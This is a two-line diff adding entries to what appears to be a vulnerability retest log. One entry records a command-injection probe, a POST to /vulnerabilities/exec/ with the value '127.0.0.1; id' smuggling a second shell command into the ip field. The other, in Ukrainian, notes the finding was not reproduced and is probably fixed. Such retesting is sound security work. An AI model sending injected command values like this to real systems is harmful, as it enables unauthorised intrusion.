@@ -1,0 +1,2 @@
+[V-01] POST /vulnerabilities/exec/  ip='127.0.0.1; id'  (security=low)
+[V-01] не відтворено (ймовірно, виправлено)
